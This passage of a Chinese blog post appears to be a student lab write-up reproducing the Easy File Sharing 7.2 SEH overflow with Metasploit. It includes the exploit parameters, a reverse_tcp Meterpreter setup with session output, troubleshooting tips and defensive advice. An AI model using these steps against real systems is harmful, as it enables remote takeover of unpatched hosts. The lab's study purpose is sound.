+<h3 id="4-4-搜索并选择利用模块"><a href="#4-4-搜索并选择利用模块" class="headerlink" title="4.4 搜索并选择利用模块"></a>4.4 搜索并选择利用模块</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">msf &gt; search easy file sharing</span><br></pre></td></tr></table></figure>
+
+<div class="image-box">
+                <img src="/images/ch5/image16.png" alt="msfconsole 中 search easy file sharing 的结果，包含 easyfilesharing_seh 与 easyfilesharing_post 等模块" title="在 Metasploit 中搜索 Easy File Sharing 对应的利用模块" class="">
+                <p class="image-box-title">在 Metasploit 中搜索 Easy File Sharing 对应的利用模块</p>
+            </div>
+
+<p>这次用的是 <code>exploit/windows/http/easyfilesharing_seh</code>（Easy File Sharing HTTP Server 7.2 SEH Overflow，CVE-2018-9059 &#x2F; EDB-39008）。看一下模块源码 <code>modules/exploits/windows/http/easyfilesharing_seh.rb</code> 的要点：</p>
+<ul>
+<li>触发方式：发送超长 <code>GET</code> 请求，4061 字节填充 + SEH 记录 + NOP + payload；</li>
+<li>目标地址：<code>Ret =&gt; 0x10019798</code>，和实验一用的是同一个 POP POP RET；</li>
+<li>默认 <code>RPORT = 80</code>；</li>
+<li>载荷坏字符：<code>\x00\x7e\x2b\x26\x3d\x25\x3a\x22\x0a\x0d\x20\x2f\x5c\x2e</code>；</li>
+<li><code>Privileged = true</code>，成功后能拿到比较高的权限。</li>
+</ul>
+<h3 id="4-5-配置参数"><a href="#4-5-配置参数" class="headerlink" title="4.5 配置参数"></a>4.5 配置参数</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">msf &gt; use exploit/windows/http/easyfilesharing_seh</span><br><span class="line">msf exploit(windows/http/easyfilesharing_seh) &gt; <span class="built_in">set</span> RHOSTS 192.168.37.128</span><br><span class="line">msf exploit(windows/http/easyfilesharing_seh) &gt; <span class="built_in">set</span> LHOST 192.168.37.129</span><br><span class="line">msf exploit(windows/http/easyfilesharing_seh) &gt; <span class="built_in">set</span> LPORT 4444</span><br><span class="line">msf exploit(windows/http/easyfilesharing_seh) &gt; <span class="built_in">set</span> payload windows/meterpreter/reverse_tcp</span><br><span class="line">msf exploit(windows/http/easyfilesharing_seh) &gt; show options</span><br></pre></td></tr></table></figure>
+
+<div class="image-box">
+                <img src="/images/ch5/image17.png" alt="show options 输出：RHOSTS 192.168.37.128、RPORT 80，payload windows/meterpreter/reverse_tcp，LHOST 192.168.37.129、LPORT 4444，Exploit target 为 Easy File Sharing 7.2 HTTP" title="加载 SEH 溢出模块，配置目标地址、端口及反向连接载荷" class="">
+                <p class="image-box-title">加载 SEH 溢出模块，配置目标地址、端口及反向连接载荷</p>
+            </div>
+
+<p><code>RHOSTS</code> 填靶机 IP，<code>LHOST</code> 填 Kali 自己的 IP——这个别填反了。如果靶机把 EFS 端口改成了 8000，还要补一句 <code>set RPORT 8000</code>，不然模块连不上目标。</p>
+<p><code>reverse_tcp</code> 是<strong>反向连接</strong>：靶机的服务进程被溢出之后，会主动回连攻击机的指定端口建立 Meterpreter 会话。这也是它能绕过大部分针对”入站连接”的防火墙策略的原因。</p>
+<h3 id="4-6-执行利用"><a href="#4-6-执行利用" class="headerlink" title="4.6 执行利用"></a>4.6 执行利用</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">msf exploit(windows/http/easyfilesharing_seh) &gt; exploit</span><br></pre></td></tr></table></figure>
+
+<p>成功的话会看到：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">[*] Started reverse TCP handler on 192.168.37.129:4444</span><br><span class="line">[+] 192.168.37.128:80 - Sending exploit ...</span><br><span class="line">[+] 192.168.37.128:80 - Exploit Sent</span><br><span class="line">[*] Sending stage (203454 bytes) to 192.168.37.128</span><br><span class="line">[*] Meterpreter session 1 opened (192.168.37.129:4444 -&gt; 192.168.37.128:49674)</span><br><span class="line">meterpreter &gt;</span><br></pre></td></tr></table></figure>
+
+<div class="image-box">
+                <img src="/images/ch5/image18.png" alt="msfconsole 执行 exploit：Started reverse TCP handler、Sending exploit、Exploit Sent、Sending stage，最后 Meterpreter session 1 opened" title="执行 exploit 成功建立 Meterpreter 会话" class="">
+                <p class="image-box-title">执行 exploit 成功建立 Meterpreter 会话</p>
+            </div>
+
+<h3 id="4-7-验证控制权限"><a href="#4-7-验证控制权限" class="headerlink" title="4.7 验证控制权限"></a>4.7 验证控制权限</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">meterpreter &gt; getuid</span><br><span class="line">meterpreter &gt; sysinfo</span><br><span class="line">meterpreter &gt; ps</span><br></pre></td></tr></table></figure>
+
+<div class="image-box">
+                <img src="/images/ch5/image19.png" alt="Meterpreter 中执行 sysinfo，输出 Computer: DESKTOP-NU93R82、OS: Windows 10 22H2+、Architecture: x64、Logged On Users: 2" title="通过 Meterpreter 执行 sysinfo，验证已成功控制目标主机" class="">
+                <p class="image-box-title">通过 Meterpreter 执行 sysinfo，验证已成功控制目标主机</p>
+            </div>
+
+<p>到这里，<strong>攻击者只用一个 HTTP 请求，就在 Windows 靶机上拿到了可交互的 Meterpreter 会话</strong>，后面可以继续提权、抓凭据、横向移动。</p>
+<h2 id="五、对比与排错"><a href="#五、对比与排错" class="headerlink" title="五、对比与排错"></a>五、对比与排错</h2><h3 id="5-1-两条路径对比"><a href="#5-1-两条路径对比" class="headerlink" title="5.1 两条路径对比"></a>5.1 两条路径对比</h3><table>
+<thead>
+<tr>
+<th align="left">对比项</th>
+<th align="left">实验一（PPT）</th>
+<th align="left">实验二（课本 7.4）</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left">漏洞编号</td>
+<td align="left">EDB-39009（<code>HEAD</code> 请求 SEH 溢出）</td>
+<td align="left">CVE-2018-9059 &#x2F; EDB-39008（<code>GET</code> 请求 SEH 溢出）</td>
+</tr>
+<tr>
+<td align="left">利用方式</td>
+<td align="left">手工执行 Python POC</td>
+<td align="left">Metasploit 模块自动化</td>
+</tr>
+<tr>
+<td align="left">载荷</td>
+<td align="left">固定 calc.exe shellcode</td>
+<td align="left">可换任意 payload（这里用 <code>reverse_tcp</code>）</td>
+</tr>
+<tr>
+<td align="left">结果</td>
+<td align="left">服务崩溃 + 弹出计算器</td>
+<td align="left">取得 Meterpreter 会话</td>
+</tr>
+<tr>
+<td align="left">特点</td>
+<td align="left">贴近漏洞本质，便于理解 SEH 覆盖全过程</td>
+<td align="left">门槛低、成功率高，更贴近实战</td>
+</tr>
+</tbody></table>
+<h3 id="5-2-遇到的问题"><a href="#5-2-遇到的问题" class="headerlink" title="5.2 遇到的问题"></a>5.2 遇到的问题</h3><table>
+<thead>
+<tr>
+<th align="left">问题</th>
+<th align="left">原因</th>
+<th align="left">解决</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left">nmap 提示 <code>Host seems down</code></td>
+<td align="left">Windows 默认不回 ICMP</td>
+<td align="left">加 <code>-Pn</code> 跳过主机发现</td>
+</tr>
+<tr>
+<td align="left">脚本报 <code>SyntaxError: Missing parentheses</code></td>
+<td align="left">原脚本是 Python 2 语法</td>
+<td align="left">用 <code>python2</code> 跑，或按 3.6 节改写成 Python 3</td>
+</tr>
+<tr>
+<td align="left"><code>TypeError: a bytes-like object is required</code></td>
+<td align="left">Python 3 的 <code>send()</code> 要 <code>bytes</code></td>
+<td align="left">字符串改成 <code>b&quot;...&quot;</code>，并用 <code>sendall()</code></td>
+</tr>
+<tr>
+<td align="left">输出 <code>Done...</code> 但靶机没反应</td>
+<td align="left">①版本不是 7.2（偏移 4061、地址 <code>0x10019798</code> 都不匹配）；②靶机是 Win8+ 且开了 DEP&#x2F;SEHOP；③端口写错（应为 8000 而不是 80）</td>
+<td align="left">核对版本与端口，换 Win7 靶机或先关闭相关防护</td>
+</tr>
+<tr>
+<td align="left">服务崩溃后没法再测</td>
+<td align="left">EFS 进程已经退出</td>
+<td align="left">重新打开程序点 <code>Start</code>，或直接还原快照</td>
+</tr>
+<tr>
+<td align="left">MSF 一直收不到会话</td>
+<td align="left"><code>LHOST</code> 不是 Kali 实际 IP、<code>LPORT</code> 被占用、靶机防火墙拦截</td>
+<td align="left">核对 IP 与端口，检查防火墙</td>
+</tr>
+</tbody></table>
+<h2 id="六、防御建议"><a href="#六、防御建议" class="headerlink" title="六、防御建议"></a>六、防御建议</h2><ol>
+<li><strong>升级或替换软件</strong>：EFS Web Server 历史漏洞太密集，不建议继续使用，更不要暴露到公网；</li>
+<li><strong>输入长度校验</strong>：对请求行、URL、用户名等所有外部输入做严格的长度与边界检查，用 <code>strncpy</code> 这类安全函数替代 <code>strcpy</code>；</li>
+<li><strong>启用系统防护</strong>：开启 DEP、ASLR 与 SEHOP，能让这类栈溢出利用大幅失效；</li>
+<li><strong>最小暴露面</strong>：用防火墙限制 80 &#x2F; 8000 端口的访问来源，Web 服务不直接对公网开放；</li>
+<li><strong>部署检测能力</strong>：WAF 拦截超长请求体和异常的 <code>HEAD</code> &#x2F; <code>GET</code> 请求；EDR &#x2F; HIDS 关注 Web 服务进程异常派生子进程（如 <code>cmd.exe</code>、PowerShell）与异常外连；Meterpreter 回连、stage 解密行为都可以作为告警点；</li>
+<li><strong>定期自查</strong>：用 <code>nmap -sV</code> 盘点对外服务与版本，及时发现老旧组件。</li>
+</ol>
+<h2 id="七、总结"><a href="#七、总结" class="headerlink" title="七、总结"></a>七、总结</h2><p>这次作业把漏洞测试的标准流程完整走了一遍：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">确认目标 → 端口/服务扫描（nmap -sV）→ 查询漏洞（searchsploit）→ 匹配利用模块 → 投递利用 → 验证结果</span><br></pre></td></tr></table></figure>
+
+<p>三条体会：</p>
+<p>第一，<strong>版本信息就是攻击者的地图</strong>。nmap 抓到 <code>Easy File Sharing Web Server</code> 这一行，攻击路径就已经确定了一半；searchsploit 里 7.2 一个版本堆了十几个溢出漏洞，也说明这个软件长期缺乏安全投入。</p>
+<p>第二，<strong>工具能降低门槛，但原理才是关键</strong>。Metasploit 把利用变成了一条命令，可如果不理解填充、SEH 覆盖、POP POP RET、NOP sled、坏字符规避这些细节，一旦环境变了（版本不同、系统不同、开了 DEP）就完全不知道该改哪里。实验一那种手工构造 POC 的方式虽然麻烦，但更能看清溢出到底发生了什么。</p>
+<p>第三，<strong>拿 Shell 不是终点</strong>。从”弹出计算器”到”Meterpreter 会话”，再到免杀、驻留、横向移动，每一步都在和防御者博弈；反过来看，防御方要做的就是在这条链路的任意一环把它打断——升级版本、输入校验、DEP&#x2F;ASLR&#x2F;SEHOP、最小暴露面、异常行为检测，都是这条链路上的断点。</p>
+<h2 id="参考资料"><a href="#参考资料" class="headerlink" title="参考资料"></a>参考资料</h2><ul>
+<li>Exploit-DB 39009：Easy File Sharing Web Server 7.2 - HEAD HTTP request SEH Buffer Overflow</li>
+<li>Exploit-DB 39008 &#x2F; CVE-2018-9059：Easy File Sharing HTTP Server 7.2 SEH Overflow（对应 Metasploit 模块 <code>exploit/windows/http/easyfilesharing_seh</code>）</li>
+<li>Metasploit Framework 模块源码：<code>modules/exploits/windows/http/easyfilesharing_seh.rb</code></li>
+<li>课件《ch5 漏洞扫描-实例》、课本 P170 第 7.4 节</li>
+</ul>
+<p>配图说明：本文部分截图取自公开博客（均遵循 CC 4.0 BY-SA 协议），来源如下，其余为实验过程记录：</p>
+<ul>
+<li><code>image1</code> ~ <code>image11</code>：<a target="_blank" rel="noopener" href="https://blog.csdn.net/2501_93582554/article/details/170915756">https://blog.csdn.net/2501_93582554/article/details/170915756</a></li>
+<li><code>image12</code> ~ <code>image19</code>：<a target="_blank" rel="noopener" href="https://blog.csdn.net/mzf_zero/article/details/171907942">https://blog.csdn.net/mzf_zero/article/details/171907942</a></li>
+</ul>
+
+        </div>
+
+        
+            <section class="post-copyright">
+                
+                    <p class="copyright-item">
+                        <span>Author:</span>
+                        <span>Ye HuaiCong</span>
+                    </p>
+                
+                
+                    <p class="copyright-item">
+                        <span>Permalink:</span>
+                        <span><a href="https://yehuaicong.github.io/2026/12/01/EasyFileSharing%E8%BF%9C%E7%A8%8B%E6%BA%A2%E5%87%BA%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/">https://yehuaicong.github.io/2026/12/01/EasyFileSharing%E8%BF%9C%E7%A8%8B%E6%BA%A2%E5%87%BA%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/</a></span>
+                    </p>
+                
+                
+                    <p class="copyright-item">
+                        <span>License:</span>
+                        <span>Copyright (c) 2019 <a target="_blank" rel="noopener" href="http://creativecommons.org/licenses/by-nc/4.0/">CC-BY-NC-4.0</a> LICENSE</span>
+                    </p>
+                
+                
+                     <p class="copyright-item">
+                         <span>Slogan:</span>
+                         <span>Do you believe in <strong>DESTINY</strong>?</span>
+                     </p>
+                
+
+            </section>
+        
+        <section class="post-tags">
+            <div>
+                <span>Tag(s):</span>
+                <span class="tag">
+                    
+                    
+                        <a href="/tags/%E4%BF%A1%E6%81%AF%E5%AE%89%E5%85%A8-%E6%BC%8F%E6%B4%9E%E6%89%AB%E6%8F%8F-%E7%BC%93%E5%86%B2%E5%8C%BA%E6%BA%A2%E5%87%BA-SEH-nmap-searchsploit-Exploit-DB-Metasploit-Meterpreter-Easy-File-Sharing/"># 信息安全, 漏洞扫描, 缓冲区溢出, SEH, nmap, searchsploit, Exploit-DB, Metasploit, Meterpreter, Easy File Sharing</a>
+                    
+                        
+                </span>
+            </div>
+            <div>
+                <a href="javascript:window.history.back();">back</a>
+                <span>· </span>
+                <a href="/">home</a>
+            </div>
+        </section>
+        <section class="post-nav">
+            
+            
+            <a class="next" rel="next" href="/2026/11/27/Meterpreter%E8%BF%9C%E7%A8%8B%E6%8E%A7%E5%88%B6%E4%B8%8E%E4%B8%80%E5%8F%A5%E8%AF%9D%E6%9C%A8%E9%A9%AC/">Meterpreter 远程控制与一句话木马</a>
+            
+        </section>
+
+
+    </article>
+</div>
+
+            </div>
+            <footer id="footer" class="footer">
+    <div class="copyright">
+        <span>© Ye HuaiCong | Powered by <a href="https://hexo.io" target="_blank">Hexo</a> & <a href="https://github.com/Siricee/hexo-theme-Chic" target="_blank">Chic</a></span>
+    </div>
+</footer>
+
+    </div>
+</body>
+
+</html>
